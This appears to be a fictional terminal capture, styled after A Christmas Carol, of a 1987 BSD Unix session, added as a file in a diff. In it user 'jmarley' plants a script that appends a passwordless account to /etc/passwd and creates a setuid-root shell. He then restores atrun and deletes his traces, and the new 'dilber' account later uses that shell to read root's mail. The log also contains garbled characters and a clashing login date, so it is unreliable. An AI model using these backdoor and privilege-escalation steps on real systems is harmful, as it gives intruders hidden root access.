@@ -1,0 +1,94 @@
+*** CORNHILL LINE MONITOR  TTY07  CAPTURE ON  24-DEC-87 23:40 ***
+
+4.3 BSD UNIX (cornhill) (tty07)
+
+login: jmarley
+Password:
+Last login: Wed Dec 24 17:58:12 1980 on tty07
+4.3 BSD UNIX #3: Mon Nov 16 10:12:44 GMT 1987
+
+Welcome to cornhill, SCROOGE & MARLEY.
+Report problems to cratchit.
+Office closed 25 Dec and 26 Dec. The machine stays up.
+
+% who
+cratchit tty02   Dec 24 17:02
+jmarley  tty07   Dec 24 23:41
+% ps ax
+  Pæ¶ÌŒID TT STAT  TIME COMMAND
+    0 ?  D     0:31 swapper
+    1 ?  I     0:02 init
+    2 ?  D     0:00 pagedaemon
+   71 ?  I     0:09 /etc/cron
+   77 ?  I     0:01 /usr/lib/lpd
+ 3902 02 I     0:00 -csh (cratchit)
+ 4471 07 S     0:00 -csh (jmarley)
+ 4479 07 R     0:00 ps ax
+% cp /usr/lib/atrun /tmp/.a
+% cat > .mx
+#!/bin/sh
+echo 'dilber::1225:10:Charwoman:/usr/spool/.d:/bin/csh' >> /etc/passwd
+cp /bin/sh /usr/lib/uucp/.x
+chmod 47555 /usr/lib/uucp/.x
+^D
+% chmod 755 .mx
+% postboy .mx /usr/lib/crontab
+postboy .mx /usr/lib/atrbun
+% sleep 600
+% grep dilber /etc/passwd
+dilber::1225:10:Charwoman:/usr/spool/.d:/bin/csh
+% ls -l /usr/lib/uucp/.x
+-rwsr-xr-x  1 root        23552 Dec 24 23:50 /usr/lib/uucp/.x
+% /usr/lib/uucp/.x
+# cp /tmp/.a /usr/lib/atrun
+# rm /tmp/.a
+# ^D
+% rm .mx
+% ls -a
+.
+..
+.cshrc
+.login
+.plan
+ledgers
+% logout
+*** CORNHILL LINE MONITOR  TTY07  CAPTURE OFF 25-DEC-87 00:04 ***
+*** CORNHILL LINE MONITOR  TTY07  CAPTURE ON  25-DEC-87 23:51 ***
+
+4.3 BSD UNIX (cornhill) (tty07)
+
+login: dilber
+4.3 BSD UNIX #3: Mon Nov 16 10:12:44 GMT 1987
+
+Welcome to cornhill, SCROOGE & MARLEY.
+Report problems to cratchit.
+Office closed 25 Dec and 26 Dec. The machine stays up.
+
+No directory! Logging in with home=/
+% who
+dilber   tty07   Dec 25¡å 23:52
+% /usr/lib/uucp/.x
+# ls /usr/spool/mail
+cratchit
+fezziwig
+fred
+root
+scrooge
+topper
+# grep -l -i marley /usr/spool/mail/*
+/usr/spool/mail/root
+# more /usr/spool/mail/root
+From scrooge Thu Dec 24 16:47:03 1987
+To: root
+Subject: Marley's account
+
+Cratchit,
+
+Leave Marley's account where it is. Closing it means paperwork,
+and paperwork costs money.
+
+E.S.
+--More--(91%)q
+# ^D
+% logout
+*** CORNHILL LINE MONITOR  TTY07  CAPTURE OFF 26-DEC-87 00:05 ***
